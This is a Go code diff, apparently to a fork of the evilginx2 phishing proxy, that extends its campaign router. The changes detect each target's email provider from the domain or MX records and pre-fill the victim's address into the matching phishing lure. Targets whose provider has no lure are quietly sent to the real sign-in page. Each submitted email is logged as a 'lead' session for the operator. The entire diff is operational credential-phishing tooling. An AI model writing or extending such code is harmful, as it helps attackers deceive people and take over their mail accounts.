@@ -18,6 +18,7 @@ import (
 	"sync"
 	"time"
 
+	"github.com/kgretzky/evilginx2/database"
 	"github.com/kgretzky/evilginx2/log"
 )
 
@@ -142,10 +143,74 @@ func defaultCampaignProvider(domain string) string {
 	switch domain {
 	case "gmail.com", "googlemail.com":
 		return "google"
-	case "outlook.com", "hotmail.com", "live.com", "msn.com", "passport.com":
+	case "outlook.com", "hotmail.com", "live.com", "msn.com", "passport.com",
+		"hotmail.co.uk", "hotmail.fr", "hotmail.de", "hotmail.es", "hotmail.it",
+		"outlook.co.uk", "outlook.fr", "outlook.de", "outlook.com.au", "outlook.in",
+		"live.co.uk", "live.fr", "live.de", "live.in":
 		return "microsoft"
+	case "163.com", "126.com", "yeah.net":
+		return "netease"
 	}
 	return ""
+}
+
+// campaignExternalProvider describes a real provider that has no dedicated lure
+// configured. The universal link records the email as a lead and hands the
+// visitor to the provider's own sign-in page instead of showing the wrong
+// provider's lure.
+type campaignExternalProvider struct {
+	key   string
+	label string
+	url   string
+}
+
+var campaignExternalProviders = map[string]campaignExternalProvider{
+	"yahoo.com": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"}, "yahoo.co.uk": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"}, "yahoo.fr": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"}, "yahoo.de": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"}, "yahoo.co.in": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"}, "ymail.com": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"}, "rocketmail.com": {key: "yahoo", label: "Yahoo Mail", url: "https://login.yahoo.com/"},
+	"icloud.com": {key: "icloud", label: "iCloud Mail", url: "https://www.icloud.com/"}, "me.com": {key: "icloud", label: "iCloud Mail", url: "https://www.icloud.com/"}, "mac.com": {key: "icloud", label: "iCloud Mail", url: "https://www.icloud.com/"},
+	"aol.com":   {key: "aol", label: "AOL Mail", url: "https://login.aol.com/"},
+	"proton.me": {key: "proton", label: "Proton Mail", url: "https://mail.proton.me/"}, "protonmail.com": {key: "proton", label: "Proton Mail", url: "https://mail.proton.me/"}, "pm.me": {key: "proton", label: "Proton Mail", url: "https://mail.proton.me/"},
+	"zoho.com": {key: "zoho", label: "Zoho Mail", url: "https://accounts.zoho.com/signin"}, "zohomail.com": {key: "zoho", label: "Zoho Mail", url: "https://accounts.zoho.com/signin"},
+	"yandex.com": {key: "yandex", label: "Yandex Mail", url: "https://passport.yandex.com/auth"}, "yandex.ru": {key: "yandex", label: "Yandex Mail", url: "https://passport.yandex.com/auth"}, "ya.ru": {key: "yandex", label: "Yandex Mail", url: "https://passport.yandex.com/auth"},
+	"gmx.com": {key: "gmx", label: "GMX", url: "https://www.gmx.com/"}, "gmx.net": {key: "gmx", label: "GMX", url: "https://www.gmx.com/"}, "gmx.de": {key: "gmx", label: "GMX", url: "https://www.gmx.com/"},
+	"mail.com": {key: "mailcom", label: "mail.com", url: "https://www.mail.com/"}, "email.com": {key: "mailcom", label: "mail.com", url: "https://www.mail.com/"},
+	"mail.ru": {key: "mailru", label: "Mail.ru", url: "https://account.mail.ru/login"}, "bk.ru": {key: "mailru", label: "Mail.ru", url: "https://account.mail.ru/login"}, "list.ru": {key: "mailru", label: "Mail.ru", url: "https://account.mail.ru/login"}, "inbox.ru": {key: "mailru", label: "Mail.ru", url: "https://account.mail.ru/login"},
+	"fastmail.com": {key: "fastmail", label: "Fastmail", url: "https://app.fastmail.com/login"}, "fastmail.fm": {key: "fastmail", label: "Fastmail", url: "https://app.fastmail.com/login"},
+	"tutanota.com": {key: "tuta", label: "Tuta Mail", url: "https://app.tuta.com/"}, "tuta.com": {key: "tuta", label: "Tuta Mail", url: "https://app.tuta.com/"}, "tuta.io": {key: "tuta", label: "Tuta Mail", url: "https://app.tuta.com/"},
+	"hey.com": {key: "hey", label: "HEY", url: "https://app.hey.com/"},
+	"qq.com":  {key: "qq", label: "QQ Mail", url: "https://mail.qq.com/"}, "foxmail.com": {key: "qq", label: "QQ Mail", url: "https://mail.qq.com/"},
+	"web.de": {key: "webde", label: "Web.de", url: "https://web.de/"}, "orange.fr": {key: "orange", label: "Orange Mail", url: "https://login.orange.fr/"}, "laposte.net": {key: "laposte", label: "La Poste", url: "https://www.laposte.net/"}, "seznam.cz": {key: "seznam", label: "Seznam Mail", url: "https://email.seznam.cz/"},
+}
+
+func campaignExternalFor(domain string) (campaignExternalProvider, bool) {
+	p, ok := campaignExternalProviders[strings.ToLower(strings.TrimPrefix(domain, "."))]
+	return p, ok
+}
+
+// campaignDetectedHandoff returns the label and real sign-in URL for a detected
+// provider that is not configured as a lure in this campaign.
+func campaignDetectedHandoff(provider, domain string) (label, handoff string) {
+	switch strings.ToLower(provider) {
+	case "google", "gmail":
+		return "Google", "https://accounts.google.com/"
+	case "microsoft", "microsoft-consumer", "outlook", "msoft":
+		return "Microsoft", "https://login.microsoftonline.com/"
+	case "microsoft-work", "microsoft365", "office365":
+		return "Microsoft 365", "https://login.microsoftonline.com/"
+	case "netease", "163", "126":
+		return "163 Mail", "https://mail.163.com/"
+	}
+	if ext, ok := campaignExternalFor(domain); ok {
+		return ext.label, ext.url
+	}
+	return "", ""
+}
+
+func campaignOtherProviderFor(email string) (key, label, handoff string) {
+	dom := campaignEmailDomain(email)
+	if ext, ok := campaignExternalFor(dom); ok {
+		return ext.key, ext.label, ext.url
+	}
+	return "", "", ""
 }
 
 var campaignLookupMX = func(ctx context.Context, name string) ([]*net.MX, error) {
@@ -206,7 +271,11 @@ func campaignProviderFor(cp *Campaign, email string) string {
 		return p
 	}
 	if cp.MXLookup {
-		return detectCampaignProviderFromMX(dom)
+		p := detectCampaignProviderFromMX(dom)
+		if p == "microsoft" && campaignProviderAvailable(cp, "microsoft-work") {
+			return "microsoft-work"
+		}
+		return p
 	}
 	return ""
 }
@@ -219,10 +288,12 @@ func campaignProviderAvailable(cp *Campaign, provider string) bool {
 		return true
 	}
 	aliases := map[string][]string{
-		"google":    {"google", "gmail"},
-		"gmail":     {"google", "gmail"},
-		"microsoft": {"microsoft", "microsoft-consumer", "outlook", "msoft"},
-		"outlook":   {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"google":         {"google", "gmail"},
+		"gmail":          {"google", "gmail"},
+		"microsoft":      {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"outlook":        {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"microsoft-work": {"microsoft-work", "microsoft365", "office365"},
+		"netease":        {"netease", "163", "126", "mail163"},
 	}
 	for _, alt := range aliases[strings.ToLower(provider)] {
 		if _, ok := cp.Providers[alt]; ok {
@@ -240,10 +311,12 @@ func campaignProviderKey(cp *Campaign, provider string) string {
 		return provider
 	}
 	aliases := map[string][]string{
-		"google":    {"google", "gmail"},
-		"gmail":     {"google", "gmail"},
-		"microsoft": {"microsoft", "microsoft-consumer", "outlook", "msoft"},
-		"outlook":   {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"google":         {"google", "gmail"},
+		"gmail":          {"google", "gmail"},
+		"microsoft":      {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"outlook":        {"microsoft", "microsoft-consumer", "outlook", "msoft"},
+		"microsoft-work": {"microsoft-work", "microsoft365", "office365"},
+		"netease":        {"netease", "163", "126", "mail163"},
 	}
 	for _, alt := range aliases[strings.ToLower(provider)] {
 		if _, ok := cp.Providers[alt]; ok {
@@ -264,6 +337,8 @@ func campaignProviderLabel(key string, p CampaignProvider) string {
 		return "Microsoft"
 	case "microsoft-work", "microsoft365", "office365":
 		return "Microsoft 365"
+	case "netease", "163", "126", "mail163":
+		return "163 / NetEase Mail"
 	default:
 		if key == "" {
 			return "Continue"
@@ -407,18 +482,45 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 
+	secret := p.cfg.GetCampaignSecret()
+	now := time.Now()
 	token := strings.TrimSpace(r.URL.Query().Get("t"))
 	var payload *campaignTokenPayload
-	var tokenErr error
 	if token != "" {
-		payload, tokenErr = DecodeCampaignToken(p.cfg.GetCampaignSecret(), token, time.Now())
-		if tokenErr == nil && !strings.EqualFold(payload.Slug, cp.Slug) {
-			payload = nil
-			tokenErr = fmt.Errorf("wrong campaign")
-		}
-		if tokenErr != nil {
+		if pl, err := DecodeCampaignToken(secret, token, now); err == nil && strings.EqualFold(pl.Slug, cp.Slug) {
+			payload = pl
+		} else {
 			token = ""
 		}
+	}
+	// Sender software appends the recipient address directly. Accept the
+	// project's login_hint merge parameter plus common aliases; mint the same
+	// opaque token server-side so the email never stays in our own URLs/cookies.
+	rawEmail := ""
+	if payload == nil {
+		for _, k := range []string{"login_hint", "email", "e"} {
+			if v := strings.TrimSpace(r.URL.Query().Get(k)); v != "" {
+				rawEmail = v
+				break
+			}
+		}
+		if rawEmail != "" {
+			if norm, err := normalizeCampaignEmail(rawEmail); err == nil {
+				rawEmail = norm
+				if tok, exp, err := EncodeCampaignToken(secret, cp, rawEmail, now); err == nil {
+					token = tok
+					payload = &campaignTokenPayload{Email: rawEmail, Slug: cp.Slug, Exp: exp}
+				}
+			}
+		}
+	}
+	email := ""
+	if payload != nil {
+		email = payload.Email
+	}
+	displayEmail, invalidEmail := email, ""
+	if displayEmail == "" && rawEmail != "" {
+		displayEmail, invalidEmail = rawEmail, rawEmail
 	}
 
 	// Provider selection from the fallback page wins when valid.
@@ -430,8 +532,10 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 			provider = ""
 		}
 	}
-	if provider == "" && payload != nil {
-		if detected := campaignProviderFor(cp, payload.Email); detected != "" {
+	detected := ""
+	if provider == "" && email != "" {
+		detected = campaignProviderFor(cp, email)
+		if detected != "" {
 			provider = campaignProviderKey(cp, detected)
 		}
 	}
@@ -439,6 +543,15 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 		if pv, ok := cp.Providers[provider]; ok {
 			target := strings.TrimSpace(pv.URL)
 			if u, err := url.Parse(target); err == nil && (u.Scheme == "https" || u.Scheme == "http") && u.Host != "" {
+				if email != "" {
+					// Google's identifier page prefills from Email=; Microsoft
+					// and the other lures use the project's login_hint merge field.
+					hintKey := "login_hint"
+					if provider == "google" || provider == "gmail" {
+						hintKey = "Email"
+					}
+					target = appendCampaignQuery(target, hintKey, email)
+				}
 				if token != "" {
 					target = appendCampaignQuery(target, "cid", token)
 					if base := p.campaignBaseDomain(); base != "" {
@@ -458,6 +571,26 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 				return
 			}
 		}
+	}
+
+	// Unresolved email: record it as a lead before showing a handoff or the
+	// provider chooser. Known providers without a lure go to their real sign-in
+	// page; unknown domains keep the email pre-filled and offer the configured
+	// providers (carrying the opaque token so the lead is still associated).
+	handoffLabel, handoffURL := "", ""
+	if email != "" {
+		leadProvider := detected
+		if leadProvider == "" {
+			if k, l, u := campaignOtherProviderFor(email); k != "" {
+				leadProvider, handoffLabel, handoffURL = k, l, u
+			}
+		} else {
+			handoffLabel, handoffURL = campaignDetectedHandoff(leadProvider, campaignEmailDomain(email))
+		}
+		if leadProvider == "" {
+			leadProvider = "unknown"
+		}
+		p.recordCampaignLead(r, cp, email, leadProvider, handoffLabel)
 	}
 
 	// Unknown/unresolved provider: render the configurable fallback page.
@@ -485,15 +618,64 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 	page = strings.ReplaceAll(page, "__PROVIDERS__", campaignProviderButtons(cp, token))
 	name := firstNonEmpty(strings.TrimSpace(cp.Name), cp.Slug)
 	page = strings.ReplaceAll(page, "__CAMPAIGN_NAME__", html.EscapeString(name))
+	page = strings.ReplaceAll(page, "__EMAIL__", htmlAttrEscape(displayEmail))
+	page = strings.ReplaceAll(page, "__SLUG__", htmlAttrEscape(cp.Slug))
+	page = strings.ReplaceAll(page, "__HANDOFF_URL__", htmlAttrEscape(handoffURL))
+	page = strings.ReplaceAll(page, "__HANDOFF_LABEL__", htmlAttrEscape(handoffLabel))
+	formError := ""
+	if invalidEmail != "" {
+		formError = "Enter a valid email address."
+	}
+	page = strings.ReplaceAll(page, "__FORM_ERROR__", htmlAttrEscape(formError))
+	formNote := ""
+	if email != "" && handoffURL == "" && invalidEmail == "" && detected == "" {
+		formNote = "We could not identify your email provider automatically. Choose one below or try another address."
+	}
+	page = strings.ReplaceAll(page, "__FORM_NOTE__", htmlAttrEscape(formNote))
 	page = strings.ReplaceAll(page, "__DESTINATION__", "")
 	page = strings.ReplaceAll(page, "__DELAY__", "30")
 	w.Header().Set("Content-Type", "text/html; charset=utf-8")
 	_, _ = w.Write([]byte(page))
 }
 
+// recordCampaignLead stores an unresolved-provider email both in the durable
+// captures log and as a session row so the operator sees the lead in Sessions.
+func (p *HttpProxy) recordCampaignLead(r *http.Request, cp *Campaign, email, provider, label string) {
+	ip := campaignClientIP(r.RemoteAddr)
+	p.recordCapture(map[string]interface{}{
+		"variant": "provider-router", "campaign": cp.Slug, "email": email,
+		"provider": provider, "provider_label": label,
+		"host": r.Host, "ip": ip,
+	})
+	if p.db == nil {
+		return
+	}
+	s, err := NewSession("campaign")
+	if err != nil {
+		return
+	}
+	base := p.campaignBaseDomain()
+	if base == "" {
+		base = "localhost"
+	}
+	landing := "https://go." + base + "/c/" + cp.Slug
+	if err := p.db.CreateSession(s.Id, "campaign", landing, r.UserAgent(), ip); err != nil {
+		return
+	}
+	_ = p.db.SetSessionUsername(s.Id, email)
+	_ = p.db.SetSessionStage(s.Id, database.StageEmail)
+	_ = p.db.SetSessionCustom(s.Id, "campaign", cp.Slug)
+	_ = p.db.SetSessionCustom(s.Id, "lead_email", email)
+	_ = p.db.SetSessionCustom(s.Id, "provider", provider)
+	if label != "" {
+		_ = p.db.SetSessionCustom(s.Id, "provider_label", label)
+	}
+}
+
 func redactCampaignParam(key, value string) string {
-	lk := strings.ToLower(key)
-	if strings.Contains(lk, "email") || strings.Contains(lk, "mail") || strings.Contains(lk, "token") ||
+	lk := strings.ToLower(strings.TrimSpace(key))
+	if lk == "login_hint" || lk == "identifier" || lk == "user" || lk == "username" ||
+		strings.Contains(lk, "email") || strings.Contains(lk, "mail") || strings.Contains(lk, "token") ||
 		strings.Contains(lk, "pass") || strings.Contains(lk, "code") || strings.Contains(lk, "secret") {
 		return "<redacted>"
 	}
